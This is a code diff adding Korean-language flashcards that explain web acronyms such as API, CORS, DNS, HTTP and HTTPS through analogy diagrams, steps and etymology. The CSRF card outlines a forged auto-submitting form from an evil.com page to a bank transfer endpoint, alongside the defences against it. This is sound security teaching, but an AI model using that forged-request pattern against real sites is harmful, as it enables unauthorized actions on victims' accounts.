@@ -349,6 +349,34 @@ html.pc .bs-list{padding:16px 32px}
 html.pc .bs-foot{padding:12px 32px 18px}
 html.pc .bs-acr{min-width:96px;max-width:140px}
 html.pc .bs-sub{margin-left:106px}
+.mc{margin:12px 0 0;background:#fff;border-radius:14px;padding:12px 10px 14px;border:1px solid var(--line);text-align:left}
+.mc-h{font-size:12px;font-weight:700;color:var(--g-ink);margin:0 0 6px;display:flex;align-items:center;gap:6px}
+.mc-svg{margin:0 -6px}
+.mc-svg svg{display:block;width:100%;height:auto;font-family:"Noto Sans KR",sans-serif}
+.mc-svg rect,.mc-svg circle{stroke-width:.6}
+.mc-svg .th{font-size:14px;font-weight:700}
+.mc-svg .ts{font-size:12px;fill:#6B7684}
+.mc-svg .c-blue>rect,.mc-svg .c-blue>circle{fill:#E6F1FB;stroke:#185FA5}.mc-svg .c-blue>text{fill:#0C447C}
+.mc-svg .c-amber>rect{fill:#FAEEDA;stroke:#854F0B}.mc-svg .c-amber>text{fill:#633806}
+.mc-svg .c-teal>rect{fill:#E1F5EE;stroke:#0F6E56}.mc-svg .c-teal>text{fill:#085041}
+.mc-svg .c-gray>rect{fill:#F1EFE8;stroke:#5F5E5A}.mc-svg .c-gray>text{fill:#444441}
+.mc-svg .c-purple>rect{fill:#EEEDFE;stroke:#534AB7}.mc-svg .c-purple>text{fill:#3C3489}
+.mc-svg .c-coral>rect{fill:#FAECE7;stroke:#993C1D}.mc-svg .c-coral>text{fill:#712B13}
+.mc-svg .c-red>rect{fill:#FCEBEB;stroke:#A32D2D}.mc-svg .c-red>text{fill:#791F1F}
+.mc-svg .c-pink>rect{fill:#FBEAF0;stroke:#993556}.mc-svg .c-pink>text{fill:#72243E}
+.mc-svg [class^="c-"]>text.ts{opacity:.8}
+.mc-map{display:flex;flex-wrap:wrap;gap:5px;margin:8px 0 0}
+.mc-map span{font-size:12px;padding:4px 8px;border-radius:99px;background:var(--bg);color:var(--ink2);line-height:1.35}
+.mc-map b{color:var(--ink);font-weight:700}
+.mc-lb{font-size:11.5px;font-weight:700;color:var(--mute);margin:12px 0 4px}
+.mc-steps{margin:0;padding-left:20px;font-size:13.5px;line-height:1.6;color:var(--ink)}
+.mc-steps li+li{margin-top:2px}
+.mc code{font-family:var(--mono);font-size:12px;background:var(--bg);padding:1px 5px;border-radius:5px;overflow-wrap:anywhere}
+.mc-og{display:grid;grid-template-columns:repeat(auto-fit,minmax(104px,1fr));gap:5px}
+.mc-og div{background:var(--bg);border-radius:9px;padding:6px 8px;font-size:12.5px;line-height:1.4;color:var(--ink2)}
+.mc-og b{display:block;color:var(--ink);font-weight:700;font-family:var(--mono);font-size:12.5px}
+.mc-tr{margin:10px 0 0;font-size:13px;line-height:1.55;color:#C46A00;background:#FFF6EA;border-radius:9px;padding:8px 10px}
+.vb-ic{font-size:11px;font-weight:700;color:var(--g-ink);background:var(--g-bg);border-radius:6px;padding:2px 6px;margin-left:4px}
 </style>
 </head>
 <body>
@@ -1471,6 +1499,622 @@ const IMP = {};
 for (const [lv, by] of Object.entries(IMP_T)) for (const [w, s] of Object.entries(by)) s.split("|").forEach(a => IMP[w + ":" + a] = +lv);
 for (const [lv, by] of Object.entries(IMP_A)) for (const [w, s] of Object.entries(by)) s.split("|").forEach(a => IMP["A:" + w + ":" + a] = +lv);
 
+// 약어 기억 카드: 그림 = 생활 비유, 글 = 실제 동작. key = "주차:약어"
+// map: [비유, 실제] · steps: 실제 동작(HTML 허용, <code>) · origin: [단어, 풀이] · trap: 헷갈림
+const MK = id => `<defs><marker id="${id}" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse"><path d="M2 1L8 5L2 9" fill="none" stroke="context-stroke" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></marker></defs>`;
+const CARDS = {};
+
+/* ───────── Week 5 · batch 1 (확정) ───────── */
+CARDS["5:API"] = {
+  svg: `<svg viewBox="0 0 380 130">${MK("m5api")}
+<g class="c-blue"><rect x="20" y="30" width="90" height="64" rx="8"/><text class="th" x="65" y="62" text-anchor="middle" dominant-baseline="central">손님</text></g>
+<g class="c-amber"><rect x="145" y="22" width="90" height="80" rx="8"/><text class="th" x="190" y="46" text-anchor="middle" dominant-baseline="central">메뉴판</text><text class="ts" x="190" y="68" text-anchor="middle" dominant-baseline="central">김치찌개</text><text class="ts" x="190" y="86" text-anchor="middle" dominant-baseline="central">된장찌개</text></g>
+<g class="c-gray"><rect x="270" y="30" width="90" height="64" rx="8" stroke-dasharray="4 3"/><text class="th" x="315" y="54" text-anchor="middle" dominant-baseline="central">주방</text><text class="ts" x="315" y="74" text-anchor="middle" dominant-baseline="central">안은 안 보임</text></g>
+<line x1="112" y1="52" x2="142" y2="52" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5api)"/>
+<line x1="237" y1="52" x2="267" y2="52" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5api)"/>
+<line x1="267" y1="80" x2="112" y2="80" stroke="#888780" stroke-width="1" stroke-dasharray="3 3" marker-end="url(#m5api)"/>
+<text class="ts" x="190" y="122" text-anchor="middle">메뉴판에 있는 것만 주문할 수 있다</text></svg>`,
+  map: [["손님", "클라이언트 앱"], ["메뉴판", "API 명세"], ["주방", "서버 내부"], ["음식", "JSON 응답"]],
+  steps: [`클라이언트가 명세에 적힌 주소로 요청: <code>GET /users/1</code>`, `서버가 내부 로직과 DB를 거쳐 처리`, `정해진 형식으로 응답: <code>200 {"id":1,…}</code>`],
+  origin: [["Application", "프로그램끼리"], ["Programming", "코드로 호출하는"], ["Interface", "약속된 접점"]],
+  trap: `UI는 사람이 누르는 화면, API는 프로그램이 부르는 주소 목록.`
+};
+CARDS["5:ASGI"] = {
+  svg: `<svg viewBox="0 0 380 140">${MK("m5asgi")}
+<g class="c-gray"><rect x="20" y="34" width="96" height="60" rx="8"/><text class="th" x="68" y="56" text-anchor="middle" dominant-baseline="central">공항 입구</text><text class="ts" x="68" y="76" text-anchor="middle" dominant-baseline="central">승객 도착</text></g>
+<g class="c-teal"><rect x="150" y="20" width="80" height="88" rx="8"/><text class="th" x="190" y="38" text-anchor="middle" dominant-baseline="central">게이트 직원</text><text class="ts" x="190" y="60" text-anchor="middle" dominant-baseline="central">1번 서류 대기</text><text class="ts" x="190" y="78" text-anchor="middle" dominant-baseline="central">그새 2번 처리</text><text class="ts" x="190" y="96" text-anchor="middle" dominant-baseline="central">그새 3번 처리</text></g>
+<g class="c-purple"><rect x="264" y="34" width="96" height="60" rx="8"/><text class="th" x="312" y="56" text-anchor="middle" dominant-baseline="central">비행기</text><text class="ts" x="312" y="76" text-anchor="middle" dominant-baseline="central">탑승</text></g>
+<line x1="118" y1="64" x2="147" y2="64" stroke="#888780" stroke-width="1.5" marker-end="url(#m5asgi)"/>
+<line x1="232" y1="64" x2="261" y2="64" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5asgi)"/>
+<text class="ts" x="190" y="130" text-anchor="middle">기다리는 동안 다음 승객을 받는다</text></svg>`,
+  map: [["공항 입구", "Uvicorn"], ["게이트 규칙", "ASGI"], ["비행기", "FastAPI 앱"], ["서류 대기", "await"]],
+  steps: [`Uvicorn(ASGI 서버)이 HTTP 요청을 받음`, `ASGI 규격대로 앱 호출: <code>app(scope, receive, send)</code>`, `요청 1이 <code>await db.get()</code>으로 기다리는 동안 이벤트 루프가 요청 2·3을 처리`],
+  origin: [["Asynchronous", "await 동안 딴 일"], ["Server", "웹 서버와"], ["Gateway", "앱 사이 관문의"], ["Interface", "호출 규격"]],
+  trap: `예전 규격 WSGI의 W(Web)를 A(Async)로 바꾼 것. 서버 프로그램도 프레임워크도 아닌, 둘 사이의 약속.`
+};
+CARDS["5:CDN"] = {
+  svg: `<svg viewBox="0 0 380 140">${MK("m5cdn")}
+<g class="c-gray"><rect x="140" y="12" width="100" height="40" rx="8"/><text class="th" x="190" y="32" text-anchor="middle" dominant-baseline="central">본사 창고</text></g>
+<g class="c-teal"><rect x="30" y="72" width="90" height="36" rx="8"/><text class="th" x="75" y="90" text-anchor="middle" dominant-baseline="central">서울 창고</text></g>
+<g class="c-teal"><rect x="260" y="72" width="90" height="36" rx="8"/><text class="th" x="305" y="90" text-anchor="middle" dominant-baseline="central">도쿄 창고</text></g>
+<path d="M150 52 L100 70" fill="none" stroke="#B4B2A9" stroke-width="1" stroke-dasharray="3 3" marker-end="url(#m5cdn)"/>
+<path d="M230 52 L280 70" fill="none" stroke="#B4B2A9" stroke-width="1" stroke-dasharray="3 3" marker-end="url(#m5cdn)"/>
+<g class="c-blue"><circle cx="160" cy="92" r="12"/></g><line x1="146" y1="92" x2="123" y2="92" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5cdn)"/>
+<g class="c-blue"><circle cx="220" cy="92" r="12"/></g><line x1="234" y1="92" x2="257" y2="92" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5cdn)"/>
+<text class="ts" x="190" y="130" text-anchor="middle">주문하면 가까운 창고에서 바로 출발</text></svg>`,
+  map: [["본사 창고", "원본(Origin) 서버"], ["동네 창고", "엣지 서버"], ["재고", "캐시"]],
+  steps: [`DNS가 사용자와 가장 가까운 엣지 IP를 알려 줌`, `HIT: 엣지 캐시에 있으면 바로 응답`, `MISS: 원본에서 가져와 저장한 뒤 응답. 보관 기간은 <code>Cache-Control</code>이 정함`],
+  origin: [["Content", "이미지·JS·영상 파일을"], ["Delivery", "배달하는"], ["Network", "전 세계 서버망"]],
+  trap: `CDN은 원본을 대신하지 않고, 원본의 사본(캐시)을 가까이 둔다.`
+};
+CARDS["5:CORS"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5cors")}
+<g class="c-purple"><rect x="20" y="30" width="90" height="70" rx="8"/><text class="th" x="65" y="54" text-anchor="middle" dominant-baseline="central">A동 주민</text><text class="ts" x="65" y="76" text-anchor="middle" dominant-baseline="central">택배 요청</text></g>
+<g class="c-amber"><rect x="145" y="40" width="90" height="50" rx="8"/><text class="th" x="190" y="65" text-anchor="middle" dominant-baseline="central">경비원</text></g>
+<g class="c-teal"><rect x="270" y="30" width="90" height="70" rx="8"/><text class="th" x="315" y="54" text-anchor="middle" dominant-baseline="central">B동</text><text class="ts" x="315" y="76" text-anchor="middle" dominant-baseline="central">허가 명단</text></g>
+<line x1="112" y1="65" x2="142" y2="65" stroke="#7F77DD" stroke-width="1.5" marker-end="url(#m5cors)"/>
+<line x1="237" y1="65" x2="267" y2="65" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5cors)"/>
+<text class="ts" x="190" y="122" text-anchor="middle">명단에 A동이 있으면 전달</text>
+<text class="ts" x="190" y="140" text-anchor="middle">없으면 경비원이 안 넘겨줌</text></svg>`,
+  map: [["A동 주민", "a.com 페이지의 JS"], ["경비원", "브라우저"], ["B동", "api.b.com 서버"], ["명단", "Allow-Origin 헤더"]],
+  steps: [`JS가 다른 출처로 <code>fetch()</code> → 브라우저가 <code>Origin: https://a.com</code>을 붙여 보냄`, `서버가 <code>Access-Control-Allow-Origin: https://a.com</code>으로 응답`, `일치하면 브라우저가 JS에 응답을 넘김, 없으면 JS 읽기 차단 (요청 자체는 서버까지 감)`],
+  origin: [["Cross-Origin", "출처(scheme·host·port)를 넘어"], ["Resource", "응답 데이터를"], ["Sharing", "공유하는 허가"]],
+  trap: `CORS는 막는 규칙이 아니라 SOP(같은 출처 정책)를 풀어 주는 장치.`
+};
+CARDS["5:CRUD"] = {
+  svg: `<svg viewBox="0 0 380 120">${MK("m5crud")}
+<g class="c-teal"><rect x="16" y="24" width="72" height="52" rx="8"/><text class="th" x="52" y="50" text-anchor="middle" dominant-baseline="central">쓰고</text></g>
+<g class="c-blue"><rect x="112" y="24" width="72" height="52" rx="8"/><text class="th" x="148" y="50" text-anchor="middle" dominant-baseline="central">읽고</text></g>
+<g class="c-amber"><rect x="208" y="24" width="72" height="52" rx="8"/><text class="th" x="244" y="50" text-anchor="middle" dominant-baseline="central">고치고</text></g>
+<g class="c-red"><rect x="304" y="24" width="60" height="52" rx="8"/><text class="th" x="334" y="50" text-anchor="middle" dominant-baseline="central">버린다</text></g>
+<line x1="90" y1="50" x2="109" y2="50" stroke="#888780" stroke-width="1" marker-end="url(#m5crud)"/>
+<line x1="186" y1="50" x2="205" y2="50" stroke="#888780" stroke-width="1" marker-end="url(#m5crud)"/>
+<line x1="282" y1="50" x2="301" y2="50" stroke="#888780" stroke-width="1" marker-end="url(#m5crud)"/>
+<text class="ts" x="190" y="104" text-anchor="middle">메모 한 장의 일생 = 데이터의 네 가지 일</text></svg>`,
+  map: [["메모", "DB의 한 행(row)"], ["네 동작", "C·R·U·D"]],
+  steps: [`Create: <code>POST /memos</code> → <code>INSERT</code>`, `Read: <code>GET /memos/7</code> → <code>SELECT</code>`, `Update: <code>PUT·PATCH /memos/7</code> → <code>UPDATE</code>`, `Delete: <code>DELETE /memos/7</code> → <code>DELETE</code>`],
+  origin: [["Create", "만들기"], ["Read", "읽기"], ["Update", "고치기"], ["Delete", "지우기"]],
+  trap: `C·R·U·D는 개념 이름이고, HTTP와 SQL은 같은 일을 각자 다른 이름으로 부른다(POST ≠ PUT 주의).`
+};
+
+/* ───────── Week 5 · batch 2 (확정) ───────── */
+CARDS["5:CSRF"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5csrf")}
+<g class="c-blue"><rect x="16" y="30" width="96" height="70" rx="8"/><text class="th" x="64" y="52" text-anchor="middle" dominant-baseline="central">나</text><text class="ts" x="64" y="72" text-anchor="middle" dominant-baseline="central">은행 출입증</text><text class="ts" x="64" y="88" text-anchor="middle" dominant-baseline="central">목에 건 채</text></g>
+<g class="c-coral"><rect x="142" y="30" width="96" height="70" rx="8"/><text class="th" x="190" y="52" text-anchor="middle" dominant-baseline="central">몰래 끼운</text><text class="th" x="190" y="72" text-anchor="middle" dominant-baseline="central">송금 신청서</text><text class="ts" x="190" y="90" text-anchor="middle" dominant-baseline="central">사기꾼이 작성</text></g>
+<g class="c-gray"><rect x="268" y="30" width="96" height="70" rx="8"/><text class="th" x="316" y="56" text-anchor="middle" dominant-baseline="central">은행 창구</text><text class="ts" x="316" y="76" text-anchor="middle" dominant-baseline="central">출입증만 확인</text></g>
+<line x1="114" y1="65" x2="139" y2="65" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5csrf)"/>
+<line x1="240" y1="65" x2="265" y2="65" stroke="#D85A30" stroke-width="1.5" marker-end="url(#m5csrf)"/>
+<text class="ts" x="190" y="124" text-anchor="middle">출입증이 자동으로 같이 제출된다</text>
+<text class="ts" x="190" y="142" text-anchor="middle">창구는 내가 낸 신청서인 줄 안다</text></svg>`,
+  map: [["출입증", "bank.com 세션 쿠키"], ["몰래 끼운 신청서", "evil.com의 자동 제출 폼"], ["은행 창구", "bank.com 서버"]],
+  steps: [`bank.com에 로그인 → 브라우저에 세션 쿠키 저장`, `evil.com 방문 → 숨은 <code>&lt;form action="https://bank.com/transfer" method="POST"&gt;</code>가 자동 제출`, `브라우저가 bank.com 쿠키를 자동으로 붙여 보냄 → 서버는 본인 요청으로 처리`, `방어: <code>SameSite=Lax</code> 쿠키, CSRF 토큰, Origin 헤더 검사`],
+  origin: [["Cross-Site", "다른 사이트에서"], ["Request", "요청을"], ["Forgery", "위조"]],
+  trap: `XSS는 내 사이트에 스크립트를 심는 것, CSRF는 남의 사이트에서 내 쿠키로 요청을 보내게 하는 것. CORS로는 못 막는다(응답은 못 읽어도 요청은 실행됨).`
+};
+CARDS["5:DB"] = {
+  svg: `<svg viewBox="0 0 380 140">${MK("m5db")}
+<g class="c-blue"><rect x="16" y="34" width="96" height="60" rx="8"/><text class="th" x="64" y="56" text-anchor="middle" dominant-baseline="central">대출 신청서</text><text class="ts" x="64" y="76" text-anchor="middle" dominant-baseline="central">"3번 책 주세요"</text></g>
+<g class="c-amber"><rect x="142" y="34" width="96" height="60" rx="8"/><text class="th" x="190" y="56" text-anchor="middle" dominant-baseline="central">사서</text><text class="ts" x="190" y="76" text-anchor="middle" dominant-baseline="central">목록카드 확인</text></g>
+<g class="c-gray"><rect x="268" y="20" width="96" height="88" rx="8"/><text class="th" x="316" y="40" text-anchor="middle" dominant-baseline="central">서고</text><text class="ts" x="316" y="62" text-anchor="middle" dominant-baseline="central">책장 1 2 3</text><text class="ts" x="316" y="80" text-anchor="middle" dominant-baseline="central">책장 4 5 6</text></g>
+<line x1="114" y1="64" x2="139" y2="64" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5db)"/>
+<line x1="240" y1="64" x2="265" y2="64" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5db)"/>
+<text class="ts" x="190" y="130" text-anchor="middle">사서가 목록카드로 바로 찾아 꺼내 준다</text></svg>`,
+  map: [["대출 신청서", "SQL 쿼리"], ["사서", "DBMS (PostgreSQL 등)"], ["목록카드", "인덱스"], ["서고", "디스크에 저장된 테이블"]],
+  steps: [`API 서버가 쿼리를 보냄: <code>SELECT * FROM users WHERE id = 1</code>`, `DBMS가 인덱스로 위치를 찾아 행을 돌려줌`, `여러 요청이 동시에 고쳐도 트랜잭션으로 데이터가 꼬이지 않게 지킴`],
+  origin: [["Data", "자료를"], ["base", "한곳에 모아 둔 기지(저장소)"]],
+  trap: `DB는 데이터 모음 자체, DBMS는 그걸 관리하는 프로그램. REST 서버가 Stateless여도 되는 건 상태를 DB에 맡기기 때문.`
+};
+CARDS["5:DNS"] = {
+  svg: `<svg viewBox="0 0 380 170">${MK("m5dns")}
+<g class="c-blue"><rect x="16" y="62" width="80" height="48" rx="8"/><text class="th" x="56" y="86" text-anchor="middle" dominant-baseline="central">나</text></g>
+<g class="c-amber"><rect x="124" y="56" width="100" height="60" rx="8"/><text class="th" x="174" y="78" text-anchor="middle" dominant-baseline="central">114 안내원</text><text class="ts" x="174" y="98" text-anchor="middle" dominant-baseline="central">대신 물어봐 줌</text></g>
+<g class="c-gray"><rect x="256" y="14" width="108" height="36" rx="6"/><text class="ts" x="310" y="32" text-anchor="middle" dominant-baseline="central">① 총괄 안내소</text></g>
+<g class="c-gray"><rect x="256" y="68" width="108" height="36" rx="6"/><text class="ts" x="310" y="86" text-anchor="middle" dominant-baseline="central">② .com 안내소</text></g>
+<g class="c-teal"><rect x="256" y="122" width="108" height="36" rx="6"/><text class="ts" x="310" y="140" text-anchor="middle" dominant-baseline="central">③ 회사 담당자</text></g>
+<line x1="98" y1="86" x2="121" y2="86" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5dns)"/>
+<path d="M226 70 L253 34" fill="none" stroke="#888780" stroke-width="1" marker-end="url(#m5dns)"/>
+<line x1="226" y1="86" x2="253" y2="86" stroke="#888780" stroke-width="1" marker-end="url(#m5dns)"/>
+<path d="M226 102 L253 138" fill="none" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5dns)"/>
+<text class="ts" x="16" y="150">이름을 주면</text><text class="ts" x="16" y="166">번호를 알아다 준다</text></svg>`,
+  map: [["회사 이름", "도메인 (example.com)"], ["전화번호", "IP 주소"], ["114 안내원", "리졸버"], ["① ② ③", "루트 → TLD → 권한 네임서버"]],
+  steps: [`브라우저가 리졸버에 질의: "example.com의 A 레코드?" (주로 UDP 53)`, `리졸버가 루트 → <code>.com</code> TLD → 권한 네임서버 순서로 물어 IP를 받음`, `받은 IP를 TTL 동안 캐시 → 그다음 그 IP로 HTTP 연결`],
+  origin: [["Domain", "사람이 읽는 이름 영역의"], ["Name", "이름을"], ["System", "IP로 바꿔 주는 체계"]],
+  trap: `DNS는 주소만 찾아 준다. 실제 데이터는 그 IP로 HTTP를 따로 연결해 받는다.`
+};
+CARDS["5:gRPC"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5grpc")}
+<g class="c-amber"><rect x="130" y="12" width="120" height="36" rx="8"/><text class="th" x="190" y="30" text-anchor="middle" dominant-baseline="central">버튼 목록표</text></g>
+<g class="c-blue"><rect x="20" y="70" width="110" height="56" rx="8"/><text class="th" x="75" y="90" text-anchor="middle" dominant-baseline="central">내 리모컨</text><text class="ts" x="75" y="110" text-anchor="middle" dominant-baseline="central">[GetUser] 버튼</text></g>
+<g class="c-purple"><rect x="250" y="70" width="110" height="56" rx="8"/><text class="th" x="305" y="90" text-anchor="middle" dominant-baseline="central">옆방 기기</text><text class="ts" x="305" y="110" text-anchor="middle" dominant-baseline="central">실제로 실행</text></g>
+<path d="M150 48 L100 68" fill="none" stroke="#BA7517" stroke-width="1" stroke-dasharray="3 3"/>
+<path d="M230 48 L280 68" fill="none" stroke="#BA7517" stroke-width="1" stroke-dasharray="3 3"/>
+<line x1="132" y1="98" x2="247" y2="98" stroke="#7F77DD" stroke-width="1.5" marker-end="url(#m5grpc)"/>
+<text class="ts" x="190" y="146" text-anchor="middle">버튼만 누르면 옆방 기기가 움직인다</text></svg>`,
+  map: [["버튼 목록표", ".proto 파일"], ["리모컨 버튼", "자동 생성된 stub 함수"], ["옆방 기기", "다른 서버의 함수"], ["신호", "HTTP/2 + Protobuf"]],
+  steps: [`<code>.proto</code>에 서비스와 메시지 형식을 정의 → 양쪽 코드 자동 생성`, `클라이언트는 내 함수처럼 호출: <code>stub.GetUser(id=1)</code>`, `HTTP/2 위로 Protobuf 바이너리가 오가고, 스트리밍도 가능`],
+  origin: [["g", "Google (처음 만든 회사)"], ["Remote", "원격의"], ["Procedure", "함수를"], ["Call", "호출"]],
+  trap: `REST는 자원(URL)+메서드 중심, gRPC는 함수 이름 중심. 브라우저에서 직접 쓰기 어려워 주로 서버끼리 통신에 쓴다.`
+};
+CARDS["5:HATEOAS"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5hat")}
+<g class="c-gray"><rect x="16" y="20" width="132" height="96" rx="8"/><text class="th" x="82" y="44" text-anchor="middle" dominant-baseline="central">방: 주문됨</text><text class="ts" x="82" y="66" text-anchor="middle" dominant-baseline="central">문마다 표지판</text></g>
+<g class="c-teal"><rect x="160" y="24" width="88" height="32" rx="6"/><text class="ts" x="204" y="40" text-anchor="middle" dominant-baseline="central">결제 문</text></g>
+<g class="c-coral"><rect x="160" y="78" width="88" height="32" rx="6"/><text class="ts" x="204" y="94" text-anchor="middle" dominant-baseline="central">취소 문</text></g>
+<g class="c-teal"><rect x="276" y="20" width="88" height="96" rx="8"/><text class="th" x="320" y="44" text-anchor="middle" dominant-baseline="central">방: 결제됨</text><text class="ts" x="320" y="70" text-anchor="middle" dominant-baseline="central">배송 조회 문</text><text class="ts" x="320" y="88" text-anchor="middle" dominant-baseline="central">취소 문 없음</text></g>
+<line x1="250" y1="40" x2="273" y2="40" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5hat)"/>
+<text class="ts" x="190" y="142" text-anchor="middle">지금 열 수 있는 문에만 표지판이 붙는다</text></svg>`,
+  map: [["방", "현재 자원 상태"], ["문 표지판", "응답 속 링크(_links)"], ["문 열기", "링크로 다음 요청"]],
+  steps: [`<code>GET /orders/7</code> 응답에 데이터와 함께 <code>"_links": {"pay": …, "cancel": …}</code>`, `클라이언트는 URL을 외우지 않고 응답에 있는 링크로 다음 행동`, `결제되면 상태가 바뀌어 <code>cancel</code> 링크가 빠지고 <code>track</code> 링크가 생김`],
+  origin: [["Hypermedia", "링크 달린 응답이"], ["As The Engine", "원동력이 되어"], ["Of Application State", "앱 상태를 움직인다"]],
+  trap: `Richardson 성숙도 모델의 Level 3. 실무 API는 대부분 Level 2(메서드 구분)에서 멈춘다.`
+};
+
+/* ───────── Week 5 · batch 3 (확정) ───────── */
+CARDS["5:HTML"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5html")}
+<g class="c-gray"><rect x="16" y="20" width="108" height="96" rx="8"/><text class="th" x="70" y="44" text-anchor="middle" dominant-baseline="central">골조</text><text class="ts" x="70" y="66" text-anchor="middle" dominant-baseline="central">방·문·창 위치</text><text class="ts" x="70" y="84" text-anchor="middle" dominant-baseline="central">어디에 뭐가 있나</text></g>
+<g class="c-pink"><rect x="136" y="20" width="108" height="44" rx="8"/><text class="th" x="190" y="42" text-anchor="middle" dominant-baseline="central">페인트</text></g>
+<g class="c-amber"><rect x="136" y="72" width="108" height="44" rx="8"/><text class="th" x="190" y="94" text-anchor="middle" dominant-baseline="central">전기 배선</text></g>
+<g class="c-teal"><rect x="256" y="20" width="108" height="96" rx="8"/><text class="th" x="310" y="44" text-anchor="middle" dominant-baseline="central">복도 문</text><text class="ts" x="310" y="66" text-anchor="middle" dominant-baseline="central">옆 건물로</text><text class="ts" x="310" y="84" text-anchor="middle" dominant-baseline="central">바로 이동</text></g>
+<text class="ts" x="190" y="142" text-anchor="middle">골조가 있어야 칠하고 전기를 단다</text></svg>`,
+  map: [["골조", "HTML 태그 구조"], ["페인트", "CSS"], ["전기 배선", "JavaScript"], ["복도 문", "하이퍼링크 <a href>"]],
+  steps: [`서버가 <code>Content-Type: text/html</code> 문서로 응답`, `브라우저가 태그를 읽어 DOM 트리를 만듦: <code>&lt;h1&gt;</code>, <code>&lt;p&gt;</code>, <code>&lt;a href&gt;</code>`, `<code>&lt;link&gt;</code>·<code>&lt;script&gt;</code>를 보고 CSS·JS를 추가로 요청해 붙임`],
+  origin: [["HyperText", "링크로 건너뛰는 글"], ["Markup", "태그로 표시하는"], ["Language", "언어"]],
+  trap: `프로그래밍 언어가 아니다(조건문·반복이 없음). 구조만 표시한다. HTTP의 HT와 같은 HyperText.`
+};
+CARDS["5:HTTP"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5http")}
+<g class="c-blue"><rect x="16" y="40" width="80" height="56" rx="8"/><text class="th" x="56" y="68" text-anchor="middle" dominant-baseline="central">손님</text></g>
+<g class="c-amber"><rect x="122" y="14" width="136" height="44" rx="8"/><text class="th" x="190" y="30" text-anchor="middle" dominant-baseline="central">주문서</text><text class="ts" x="190" y="47" text-anchor="middle" dominant-baseline="central">무엇을 · 어디서</text></g>
+<g class="c-teal"><rect x="122" y="78" width="136" height="44" rx="8"/><text class="th" x="190" y="94" text-anchor="middle" dominant-baseline="central">답장 + 물건</text><text class="ts" x="190" y="111" text-anchor="middle" dominant-baseline="central">결과 도장 찍힘</text></g>
+<g class="c-gray"><rect x="284" y="40" width="80" height="56" rx="8"/><text class="th" x="324" y="68" text-anchor="middle" dominant-baseline="central">가게</text></g>
+<path d="M98 56 L119 40" fill="none" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5http)"/>
+<path d="M260 36 L281 52" fill="none" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5http)"/>
+<path d="M281 84 L260 100" fill="none" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5http)"/>
+<path d="M119 100 L98 84" fill="none" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5http)"/>
+<text class="ts" x="190" y="144" text-anchor="middle">정해진 양식으로 주고받는 우편 주문</text></svg>`,
+  map: [["주문서", "요청 (메서드 + 경로 + 헤더)"], ["답장", "응답 (상태 코드 + 본문)"], ["결과 도장", "200 · 404 · 500"], ["우편 양식 규칙", "프로토콜"]],
+  steps: [`TCP(또는 QUIC) 연결 위에서 요청: <code>GET /index.html HTTP/1.1</code> + <code>Host</code> 헤더`, `서버 응답: <code>HTTP/1.1 200 OK</code> + <code>Content-Type</code> + 본문`, `요청마다 독립(Stateless) → 로그인 같은 상태는 쿠키·토큰으로 따로 들고 다님`],
+  origin: [["HyperText", "하이퍼텍스트(HTML)를"], ["Transfer", "전송하는"], ["Protocol", "규약"]],
+  trap: `평문이라 중간에서 다 보인다 → 그래서 HTTPS. 이름은 HTML 전송용이지만 지금은 JSON·이미지 등 뭐든 나른다.`
+};
+CARDS["5:HTTPS"] = {
+  svg: `<svg viewBox="0 0 380 156">${MK("m5https")}
+<g class="c-blue"><rect x="16" y="56" width="80" height="52" rx="8"/><text class="th" x="56" y="82" text-anchor="middle" dominant-baseline="central">손님</text></g>
+<g class="c-amber"><rect x="130" y="52" width="120" height="60" rx="8"/><text class="th" x="190" y="72" text-anchor="middle" dominant-baseline="central">잠긴 금고</text><text class="ts" x="190" y="92" text-anchor="middle" dominant-baseline="central">안에 같은 주문서</text></g>
+<g class="c-gray"><rect x="284" y="56" width="80" height="52" rx="8"/><text class="th" x="324" y="74" text-anchor="middle" dominant-baseline="central">가게</text><text class="ts" x="324" y="92" text-anchor="middle" dominant-baseline="central">신분증 제시</text></g>
+<line x1="98" y1="82" x2="127" y2="82" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5https)"/>
+<line x1="252" y1="82" x2="281" y2="82" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5https)"/>
+<g class="c-coral"><rect x="140" y="8" width="100" height="30" rx="6"/><text class="ts" x="190" y="23" text-anchor="middle" dominant-baseline="central">엿보는 사람</text></g>
+<line x1="190" y1="38" x2="190" y2="50" stroke="#D85A30" stroke-width="1" stroke-dasharray="2 2"/>
+<text class="ts" x="190" y="134" text-anchor="middle">상자는 보여도 안의 내용은 안 보인다</text>
+<text class="ts" x="190" y="150" text-anchor="middle">가게 신분증을 먼저 확인하고 보낸다</text></svg>`,
+  map: [["잠긴 금고", "TLS 암호화"], ["가게 신분증", "서버 인증서 (CA 서명)"], ["금고 열쇠 나누기", "TLS 핸드셰이크 (ECDHE)"], ["엿보는 사람", "도청자 (공용 Wi-Fi 등)"]],
+  steps: [`TCP 연결 후 TLS 핸드셰이크: 서버 인증서를 CA로 검증하고 세션 키를 합의`, `그 키로 HTTP 메시지(경로·헤더·본문) 전체를 암호화해 주고받음`, `기본 포트는 443 (HTTP는 80)`],
+  origin: [["HTTP", "HyperText Transfer Protocol"], ["Secure", "TLS로 보호된"]],
